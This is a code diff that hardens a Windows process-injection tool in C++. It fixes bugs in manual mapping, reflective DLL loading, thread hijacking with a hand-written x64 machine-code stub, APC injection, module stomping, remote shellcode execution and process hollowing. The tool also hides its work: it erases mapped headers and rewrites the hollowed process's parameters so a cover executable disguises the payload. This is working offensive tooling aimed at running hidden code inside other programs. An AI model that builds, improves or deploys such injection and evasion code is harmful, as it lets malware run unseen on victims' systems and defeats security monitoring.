@@ -18,10 +18,15 @@ constexpr size_t kMaxThunksPerModule = 8192;
 
 std::wstring AnsiToWide(const char* s) {
     if (!s || !*s) return {};
-    int n = MultiByteToWideChar(CP_ACP, 0, s, -1, nullptr, 0);
+    // Prefer UTF-8 (common for paths); fall back to the system ANSI code page.
+    int n = MultiByteToWideChar(CP_UTF8, 0, s, -1, nullptr, 0);
+    if (n <= 0) n = MultiByteToWideChar(CP_ACP, 0, s, -1, nullptr, 0);
     if (n <= 0) return {};
     std::wstring out(static_cast<size_t>(n - 1), L'\0');
-    if (n > 1) MultiByteToWideChar(CP_ACP, 0, s, -1, out.data(), n);
+    if (n > 1) {
+        if (MultiByteToWideChar(CP_UTF8, 0, s, -1, out.data(), n) <= 0)
+            MultiByteToWideChar(CP_ACP, 0, s, -1, out.data(), n);
+    }
     return out;
 }
 
@@ -63,10 +68,13 @@ bool Injector::DirInImage(const IMAGE_DATA_DIRECTORY& dir, size_t imageSize) {
     return RvaInImage(dir.VirtualAddress, dir.Size, imageSize);
 }
 
-bool Injector::InjectLoadLibrary(MemoryManager& mm, HANDLE /*hProcess*/, const std::string& dllPath) {
+bool Injector::InjectLoadLibrary(MemoryManager& mm, HANDLE hProcess, const std::string& dllPath) {
     std::wstring wide = AnsiToWide(dllPath.c_str());
     if (wide.empty()) return false;
-    return mm.LoadRemoteModule(wide.c_str()) != nullptr;
+    MemoryManager localMm(hProcess);
+    MemoryManager& use = (hProcess && hProcess != mm.Process() && hProcess != GetCurrentProcess())
+                             ? localMm : mm;
+    return use.LoadRemoteModule(wide.c_str()) != nullptr;
 }
 
 Injector::PEHeader Injector::ParsePE(const std::vector<uint8_t>& buffer) {
@@ -146,9 +154,16 @@ bool Injector::ApplyRelocations(std::vector<uint8_t>& localImage, PIMAGE_NT_HEAD
     auto* relocEnd = reinterpret_cast<PIMAGE_BASE_RELOCATION>(
         reinterpret_cast<uint8_t*>(reloc) + relocDir.Size);
 
-    while (reloc < relocEnd && reloc->VirtualAddress && reloc->SizeOfBlock >= sizeof(IMAGE_BASE_RELOCATION)) {
+    while (reloc < relocEnd) {
+        if (reloc->SizeOfBlock < sizeof(IMAGE_BASE_RELOCATION)) return false;
         if (reinterpret_cast<uint8_t*>(reloc) + reloc->SizeOfBlock > reinterpret_cast<uint8_t*>(relocEnd)) {
             return false;
+        }
+        if (reloc->VirtualAddress == 0) {
+            // Empty/padding block — skip, do not stop scanning
+            reloc = reinterpret_cast<PIMAGE_BASE_RELOCATION>(
+                reinterpret_cast<uint8_t*>(reloc) + reloc->SizeOfBlock);
+            continue;
         }
 
         DWORD entryCount = (reloc->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
@@ -346,6 +361,8 @@ bool Injector::RunTlsCallbacks(MemoryManager& mm, void* remoteBase,
 bool Injector::RegisterExceptionTable(MemoryManager& mm, void* remoteBase, PIMAGE_NT_HEADERS64 nt) {
     const auto& exDir = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION];
     if (!exDir.VirtualAddress || !exDir.Size) return true;
+    if (exDir.VirtualAddress > nt->OptionalHeader.SizeOfImage ||
+        exDir.Size > nt->OptionalHeader.SizeOfImage - exDir.VirtualAddress) return false;
 
     void* ntdll = mm.GetRemoteModule(L"ntdll.dll");
     if (!ntdll) return false;
@@ -435,12 +452,9 @@ bool Injector::InitSecurityCookie(std::vector<uint8_t>& localImage, PIMAGE_NT_HE
     const auto& dir = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_LOAD_CONFIG];
     if (!dir.VirtualAddress || !dir.Size) return true;
     if (!DirInImage(dir, localImage.size())) return false;
-    if (dir.Size < sizeof(IMAGE_LOAD_CONFIG_DIRECTORY64)) {
-        // Older/smaller load config — skip cookie if field not present
-        if (dir.Size < offsetof(IMAGE_LOAD_CONFIG_DIRECTORY64, SecurityCookie) + sizeof(ULONGLONG)) {
-            return true;
-        }
-    }
+    // Older/smaller load config — skip cookie if the field is not present
+    if (dir.Size < offsetof(IMAGE_LOAD_CONFIG_DIRECTORY64, SecurityCookie) + sizeof(ULONGLONG))
+        return true;
 
     auto* lc = reinterpret_cast<IMAGE_LOAD_CONFIG_DIRECTORY64*>(
         localImage.data() + dir.VirtualAddress);
@@ -478,8 +492,7 @@ bool Injector::EraseHeaders(MemoryManager& mm, void* remoteBase, PIMAGE_NT_HEADE
     if (!mm.Write(remoteBase, zeros.data(), hdrSize)) return false;
 
     // Hide headers: NoAccess (or ReadOnly if target probes)
-    mm.Protect(remoteBase, hdrSize, Protection::NoAccess);
-    return true;
+    return mm.Protect(remoteBase, hdrSize, Protection::NoAccess);
 }
 
 bool Injector::CallDllMain(MemoryManager& mm, void* remoteBase, void* entryPoint) {
@@ -537,16 +550,37 @@ namespace {
 
 #pragma pack(push, 1)
 // Call remoteFn(a1,a2,a3), signal doneFlag=1, jump back to original RIP.
+// All GPRs are saved/restored so the thread resumes with its original registers.
 struct HijackCallStub {
     uint8_t  saveRsp[3]{ 0x49, 0x89, 0xE3 };                 // mov r11, rsp
     uint8_t  alignRsp[4]{ 0x48, 0x83, 0xE4, 0xF0 };          // and rsp, -16
     uint8_t  shadow[4]{ 0x48, 0x83, 0xEC, 0x20 };            // sub rsp, 0x20
+    uint8_t  pushRax{ 0x50 };
+    uint8_t  pushRbx{ 0x53 };
+    uint8_t  pushRcx{ 0x51 };
+    uint8_t  pushRdx{ 0x52 };
+    uint8_t  pushRsi{ 0x56 };
+    uint8_t  pushRdi{ 0x57 };
+    uint8_t  pushR8[2]{ 0x41, 0x50 };
+    uint8_t  pushR9[2]{ 0x41, 0x51 };
+    uint8_t  pushR10[2]{ 0x41, 0x52 };
+    uint8_t  pushR11[2]{ 0x41, 0x53 };
     uint8_t  b0[2]{ 0x48, 0xB9 }; uint64_t rcx = 0;          // mov rcx, a1
     uint8_t  b1[2]{ 0x48, 0xBA }; uint64_t rdx = 0;          // mov rdx, a2
     uint8_t  b2[2]{ 0x49, 0xB8 }; uint64_t r8 = 0;           // mov r8, a3
     uint8_t  b3[2]{ 0x49, 0xBA }; uint64_t fn = 0;           // mov r10, fn
     uint8_t  callFn[3]{ 0x41, 0xFF, 0xD2 };                  // call r10
-    uint8_t  restoreRsp[3]{ 0x4C, 0x89, 0xDC };              // mov rsp, r11
+    uint8_t  popR11[2]{ 0x41, 0x5B };
+    uint8_t  popR10[2]{ 0x41, 0x5A };
+    uint8_t  popR9[2]{ 0x41, 0x59 };
+    uint8_t  popR8[2]{ 0x41, 0x58 };
+    uint8_t  popRdi{ 0x5F };
+    uint8_t  popRsi{ 0x5E };
+    uint8_t  popRdx{ 0x5A };
+    uint8_t  popRcx{ 0x59 };
+    uint8_t  popRbx{ 0x5B };
+    uint8_t  popRax{ 0x58 };
+    uint8_t  restoreRsp[3]{ 0x4C, 0x89, 0xDC };              // mov rsp, r11 (original rsp)
     uint8_t  movDone[2]{ 0x48, 0xB8 }; uint64_t done = 0;    // mov rax, doneFlag
     uint8_t  storeDone[7]{ 0x48, 0xC7, 0x00, 0x01, 0x00, 0x00, 0x00 }; // mov qword [rax], 1
     uint8_t  b7[2]{ 0x48, 0xB8 }; uint64_t rip = 0;          // mov rax, origRip
@@ -628,6 +662,8 @@ bool ResolveThunkTableLocal(HMODULE mod, std::vector<uint8_t>& localImage, DWORD
 bool ResolveImportsLocalAslr(std::vector<uint8_t>& localImage, PIMAGE_NT_HEADERS64 nt) {
     const auto& importDir = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT];
     if (!importDir.VirtualAddress || !importDir.Size) return true;
+    if (importDir.VirtualAddress > localImage.size() ||
+        importDir.Size > localImage.size() - importDir.VirtualAddress) return false;
     size_t dirEnd = static_cast<size_t>(importDir.VirtualAddress) + importDir.Size;
     auto* desc = reinterpret_cast<PIMAGE_IMPORT_DESCRIPTOR>(localImage.data() + importDir.VirtualAddress);
     bool sawTerminator = false;
@@ -650,6 +686,8 @@ bool ResolveImportsLocalAslr(std::vector<uint8_t>& localImage, PIMAGE_NT_HEADERS
 bool ResolveDelayImportsLocalAslr(std::vector<uint8_t>& localImage, PIMAGE_NT_HEADERS64 nt) {
     const auto& delayDir = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_DELAY_IMPORT];
     if (!delayDir.VirtualAddress || !delayDir.Size) return true;
+    if (delayDir.VirtualAddress > localImage.size() ||
+        delayDir.Size > localImage.size() - delayDir.VirtualAddress) return false;
     size_t dirEnd = static_cast<size_t>(delayDir.VirtualAddress) + delayDir.Size;
     auto* desc = reinterpret_cast<PIMAGE_DELAYLOAD_DESCRIPTOR>(localImage.data() + delayDir.VirtualAddress);
     bool sawTerminator = false;
@@ -890,20 +928,23 @@ bool Injector::FinishStub(MemoryManager& mm, RemoteStub& stub, RemoteStub* outSt
     return WaitAndFreeStub(mm, stub, stubWaitMs);
 }
 
-bool Injector::InjectManualMap(MemoryManager& mm, HANDLE /*hProcess*/, const std::string& dllPath,
-                               const MapOptions& opts) {
+bool Injector::InjectManualMap(MemoryManager& mm, HANDLE hProcess, const std::string& dllPath,
+                                const MapOptions& opts) {
+    MemoryManager localMm(hProcess);
+    MemoryManager& use = (hProcess && hProcess != mm.Process() && hProcess != GetCurrentProcess())
+                             ? localMm : mm;
     std::vector<uint8_t> localImage;
     PIMAGE_NT_HEADERS64 localNt = nullptr;
     void* remoteBase = nullptr;
     bool allocated = false;
 
-    if (!PrepareImage(mm, dllPath, nullptr, localImage, localNt, remoteBase, allocated)) {
-        if (allocated && remoteBase) mm.Dealloc(remoteBase);
+    if (!PrepareImage(use, dllPath, nullptr, localImage, localNt, remoteBase, allocated)) {
+        if (allocated && remoteBase) use.Dealloc(remoteBase);
         return false;
     }
 
-    if (!ActivateImage(mm, remoteBase, localImage, localNt, opts)) {
-        if (allocated && remoteBase) mm.Dealloc(remoteBase);
+    if (!ActivateImage(use, remoteBase, localImage, localNt, opts)) {
+        if (allocated && remoteBase) use.Dealloc(remoteBase);
         return false;
     }
 
@@ -917,27 +958,30 @@ bool Injector::InjectReflective(MemoryManager& mm, HANDLE hProcess, const std::s
     return InjectManualMap(mm, hProcess, dllPath, reflective);
 }
 
-bool Injector::InjectReflectiveMemory(MemoryManager& mm, HANDLE /*hProcess*/,
-                                      const void* dllBytes, size_t dllSize,
-                                      const MapOptions& opts) {
+bool Injector::InjectReflectiveMemory(MemoryManager& mm, HANDLE hProcess,
+                                       const void* dllBytes, size_t dllSize,
+                                       const MapOptions& opts) {
     if (!dllBytes || dllSize == 0) return false;
 
     MapOptions reflective = opts;
     reflective.eraseHeaders = true;
 
+    MemoryManager localMm(hProcess);
+    MemoryManager& use = (hProcess && hProcess != mm.Process() && hProcess != GetCurrentProcess())
+                             ? localMm : mm;
     std::vector<uint8_t> localImage;
     PIMAGE_NT_HEADERS64 localNt = nullptr;
     void* remoteBase = nullptr;
     bool allocated = false;
 
-    if (!PrepareImageBuffer(mm, static_cast<const uint8_t*>(dllBytes), dllSize, nullptr,
+    if (!PrepareImageBuffer(use, static_cast<const uint8_t*>(dllBytes), dllSize, nullptr,
                             localImage, localNt, remoteBase, allocated)) {
-        if (allocated && remoteBase) mm.Dealloc(remoteBase);
+        if (allocated && remoteBase) use.Dealloc(remoteBase);
         return false;
     }
 
-    if (!ActivateImage(mm, remoteBase, localImage, localNt, reflective)) {
-        if (allocated && remoteBase) mm.Dealloc(remoteBase);
+    if (!ActivateImage(use, remoteBase, localImage, localNt, reflective)) {
+        if (allocated && remoteBase) use.Dealloc(remoteBase);
         return false;
     }
 
@@ -1072,11 +1116,16 @@ Result<ULONG_PTR> Injector::ExecuteShellcodeEx(MemoryManager& mm, const void* co
     ULONG_PTR exitStatus = 0;
     if (opts.wait) {
         LARGE_INTEGER timeout{};
-        // Negative 100ns units = relative; convert ms
-        timeout.QuadPart = -static_cast<LONGLONG>(opts.waitMs) * 10000LL;
-        if (!mm.Wait(hThread, opts.waitMs == INFINITE ? nullptr : &timeout)) {
+        // waitMs == 0 or INFINITE: wait forever (a 0 timeout would fail immediately).
+        LARGE_INTEGER* timeoutPtr = nullptr;
+        if (opts.waitMs != INFINITE && opts.waitMs != 0) {
+            // Negative 100ns units = relative; convert ms
+            timeout.QuadPart = -static_cast<LONGLONG>(opts.waitMs) * 10000LL;
+            timeoutPtr = &timeout;
+        }
+        if (!mm.Wait(hThread, timeoutPtr)) {
             mm.Close(hThread);
-            if (opts.cleanup) mm.Dealloc(remote);
+            // Do not free: the thread may still be running.
             return Result<ULONG_PTR>::Err(MakeError("wait timed out", kCtx));
         }
         NTSTATUS st = 0;
@@ -1085,7 +1134,8 @@ Result<ULONG_PTR> Injector::ExecuteShellcodeEx(MemoryManager& mm, const void* co
     }
 
     mm.Close(hThread);
-    if (opts.cleanup) mm.Dealloc(remote);
+    // Free only when the thread has finished (wait succeeded).
+    if (opts.cleanup && opts.wait) mm.Dealloc(remote);
 
     return Result<ULONG_PTR>::Ok(exitStatus);
 }
@@ -1181,9 +1231,12 @@ bool Injector::InjectThreadHijack(MemoryManager& mm, HANDLE hProcess, void* remo
         }
 
         if (mm.Syscall("NtResumeThread", hThread, &prev) != 0) {
-            mm.Dealloc(remoteCode);
-            mm.Dealloc(doneFlag);
-            break;
+            // Retry once: a failed resume leaves the thread suspended at remoteCode
+            if (mm.Syscall("NtResumeThread", hThread, &prev) != 0) {
+                mm.Dealloc(remoteCode);
+                mm.Dealloc(doneFlag);
+                break;
+            }
         }
 
         stubInfo.code = remoteCode;
@@ -1286,15 +1339,18 @@ bool Injector::InjectAPC(MemoryManager& mm, HANDLE hProcess, void* remoteFn,
     return FinishStub(mm, stubInfo, outStub, stubWaitMs);
 }
 
-bool Injector::InjectModuleStomp(MemoryManager& mm, HANDLE /*hProcess*/,
-                                 const std::string& targetModuleName, const std::string& dllPath,
-                                 const MapOptions& opts) {
+bool Injector::InjectModuleStomp(MemoryManager& mm, HANDLE hProcess,
+                                  const std::string& targetModuleName, const std::string& dllPath,
+                                  const MapOptions& opts) {
     if (targetModuleName.empty() || dllPath.empty()) return false;
 
+    MemoryManager localMm(hProcess);
+    MemoryManager& use = (hProcess && hProcess != mm.Process() && hProcess != GetCurrentProcess())
+                             ? localMm : mm;
     std::wstring hostName = NormalizeModuleName(targetModuleName.c_str());
-    void* hostBase = mm.GetRemoteModule(hostName.c_str());
+    void* hostBase = use.GetRemoteModule(hostName.c_str());
     if (!hostBase) {
-        hostBase = mm.LoadRemoteModule(hostName.c_str());
+        hostBase = use.LoadRemoteModule(hostName.c_str());
     }
     if (!hostBase) {
         std::cerr << "[-] Host module not found / failed to load: " << targetModuleName << std::endl;
@@ -1306,16 +1362,16 @@ bool Injector::InjectModuleStomp(MemoryManager& mm, HANDLE /*hProcess*/,
     void* remoteBase = nullptr;
     bool allocated = false;
 
-    if (!PrepareImage(mm, dllPath, hostBase, localImage, localNt, remoteBase, allocated)) {
+    if (!PrepareImage(use, dllPath, hostBase, localImage, localNt, remoteBase, allocated)) {
         return false;
     }
 
     if (allocated) {
-        mm.Dealloc(remoteBase);
+        use.Dealloc(remoteBase);
         return false;
     }
 
-    return ActivateImage(mm, remoteBase, localImage, localNt, opts);
+    return ActivateImage(use, remoteBase, localImage, localNt, opts);
 }
 
 // ---------------------------------------------------------------------------
@@ -1472,12 +1528,38 @@ bool Injector::SetupProcessParameters(MemoryManager& mm, void* peb, const std::w
         return false;
     }
 
+    // The environment block is a separate heap allocation (not inside
+    // paramSize) — snapshot it before pDestroy frees it.
+    std::vector<uint8_t> envBytes;
+    if (params->Environment) {
+        const wchar_t* p = static_cast<const wchar_t*>(params->Environment);
+        size_t chars = 0;
+        while (p[chars] || p[chars + 1]) ++chars; // stop at double NUL
+        chars += 2;
+        envBytes.assign(reinterpret_cast<const uint8_t*>(p),
+                        reinterpret_cast<const uint8_t*>(p) + chars * sizeof(wchar_t));
+    }
+
     std::vector<uint8_t> copy(paramSize);
     std::memcpy(copy.data(), paramsRaw, paramSize);
     pDestroy(paramsRaw);
 
     void* remoteParams = mm.Alloc(paramSize, Protection::ReadWrite);
     if (!remoteParams) return false;
+
+    void* remoteEnv = nullptr;
+    if (!envBytes.empty()) {
+        remoteEnv = mm.Alloc(envBytes.size(), Protection::ReadWrite);
+        if (!remoteEnv) {
+            mm.Dealloc(remoteParams);
+            return false;
+        }
+        if (!mm.Write(remoteEnv, envBytes.data(), envBytes.size())) {
+            mm.Dealloc(remoteEnv);
+            mm.Dealloc(remoteParams);
+            return false;
+        }
+    }
 
     const ULONG_PTR remoteBase = reinterpret_cast<ULONG_PTR>(remoteParams);
     auto& rp = *reinterpret_cast<RtlUserProcessParametersFull*>(copy.data());
@@ -1490,20 +1572,17 @@ bool Injector::SetupProcessParameters(MemoryManager& mm, void* peb, const std::w
     RebaseUStr(rp.DesktopInfo, localBase, remoteBase);
     RebaseUStr(rp.ShellInfo, localBase, remoteBase);
     RebaseUStr(rp.RuntimeData, localBase, remoteBase);
-    if (rp.Environment) {
-        auto env = reinterpret_cast<ULONG_PTR>(rp.Environment);
-        if (env >= localBase && env < localBase + paramSize) {
-            rp.Environment = reinterpret_cast<PVOID>(env - localBase + remoteBase);
-        }
-    }
+    rp.Environment = remoteEnv;
 
     if (!mm.Write(remoteParams, copy.data(), paramSize)) {
+        if (remoteEnv) mm.Dealloc(remoteEnv);
         mm.Dealloc(remoteParams);
         return false;
     }
 
     void* pebParamsField = static_cast<uint8_t*>(peb) + kPebProcessParamsOffset;
     if (!mm.Write(pebParamsField, &remoteParams, sizeof(remoteParams))) {
+        if (remoteEnv) mm.Dealloc(remoteEnv);
         mm.Dealloc(remoteParams);
         return false;
     }
@@ -1700,7 +1779,7 @@ bool Injector::ProcessHollow(const std::wstring& hostExe, const std::string& pay
 
         // Only rewrite params when cover path differs from payload path
         if (_wcsicmp(hostExe.c_str(), payloadW.c_str()) != 0) {
-            SetupProcessParameters(mm, peb, payloadW);
+            if (!SetupProcessParameters(mm, peb, payloadW)) break;
         }
 
         void* entry = static_cast<uint8_t*>(remoteBase) + entryRva;
